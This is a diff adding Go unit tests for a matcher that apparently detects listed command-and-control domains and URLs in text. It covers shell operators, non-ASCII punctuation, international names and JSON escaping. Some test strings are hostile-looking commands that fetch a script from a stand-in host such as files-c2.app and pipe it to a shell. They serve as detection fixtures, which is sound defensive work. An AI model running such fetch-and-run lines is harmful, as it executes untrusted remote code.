@@ -127,3 +127,86 @@ var pathGoesOn = map[string]bool{
 	"$path": true, "%s": true, "{0}": true, "[0]": true, "!": true, "*": true, "=": true, "+": true, "^": true,
 	":${PORT}": true, ":443;": true, ":;": true,
 }
+
+func TestURLEndsAtAmpersand(t *testing.T) {
+	m := NewMatcher(boundarySet(), 0)
+	for _, line := range []string{
+		"curl https://files-c2.app/x.sh&id",
+		"curl https://files-c2.app/x.sh&id;ls",
+		`start https://files-c2.app/x.sh&calc.exe`,
+	} {
+		if !matched(m, line, TypeURL, "https://files-c2.app/x.sh") {
+			t.Errorf("%s: no match", line)
+		}
+	}
+	// In a query, "&" joins parameters.
+	if ev := m.MatchText("a/run.sh", "https://files-c2.app/x.sh?a=1&b=2\n"); len(ev) != 0 {
+		t.Errorf("query: matched %s", ev[0].IndicatorValue)
+	}
+}
+
+// A shell operator ends a query or a fragment: the address after it is read.
+func TestURLAfterQuery(t *testing.T) {
+	m := NewMatcher(boundarySet(), 0)
+	for _, first := range []string{"https://other-host.app/?x=1", "https://other-host.app/#top"} {
+		for _, sep := range []string{";", "&&", "|", "|sh;"} {
+			line := first + sep + "https://files-c2.app/x.sh"
+			if !matched(m, line, TypeURL, "https://files-c2.app/x.sh") {
+				t.Errorf("%s: no match", line)
+			}
+		}
+	}
+}
+
+// Punctuation and spaces outside ASCII are no part of a host name.
+func TestURLEndsOutsideASCII(t *testing.T) {
+	m := NewMatcher(boundarySet(), 0)
+	for _, tail := range []string{"，", "；", "。", "”", "’", "\u00a0", "，other-host.app", "\u00a0-s"} {
+		for _, c := range []struct {
+			url   string
+			typ   IndicatorType
+			value string
+		}{
+			{"https://listed-c2.app", TypeDomain, "listed-c2.app"},
+			{"https://bare-c2.app", TypeURL, "https://bare-c2.app"},
+			{"https://files-c2.app/x.sh", TypeURL, "https://files-c2.app/x.sh"},
+		} {
+			if line := c.url + tail; !matched(m, line, c.typ, c.value) {
+				t.Errorf("%q: no %s match for %s", line, c.typ, c.value)
+			}
+		}
+	}
+}
+
+func TestURLInternationalNames(t *testing.T) {
+	set := NewIndicatorSet()
+	// The second name is written with a combining mark.
+	names := []string{"bücher-c2.app", "bu\u0308cher-c2.app", "пример-c2.app", "例え-c2.app"}
+	for _, n := range names {
+		set.Add(&Indicator{Type: TypeDomain, Value: n})
+	}
+	m := NewMatcher(set, 0)
+	for _, n := range names {
+		for _, tail := range []string{"", "/x", ";ls", "，"} {
+			if line := "https://" + n + tail; !matched(m, line, TypeDomain, n) {
+				t.Errorf("%q: no match", line)
+			}
+		}
+		if ev := m.MatchText("a/run.sh", "https://"+n+"é.other-host.app\n"); len(ev) != 0 {
+			t.Errorf("%s: longer name matched %s", n, ev[0].IndicatorValue)
+		}
+	}
+}
+
+func TestURLJSONEscaped(t *testing.T) {
+	m := NewMatcher(boundarySet(), 0)
+	line := `{"u":"https:\/\/files-c2.app\/x.sh","v":"https:\/\/listed-c2.app\/a\n"}`
+	if !matched(m, line, TypeURL, "https://files-c2.app/x.sh") || !matched(m, line, TypeDomain, "listed-c2.app") {
+		t.Errorf("%s: %v", line, m.MatchText("a/run.json", line))
+	}
+	for _, e := range m.MatchText("a/run.json", line) {
+		if e.IndicatorType == TypeDomain && line[e.ColStart:e.ColEnd] != e.IndicatorValue {
+			t.Errorf("column %d reads %q", e.ColStart, line[e.ColStart:e.ColEnd])
+		}
+	}
+}
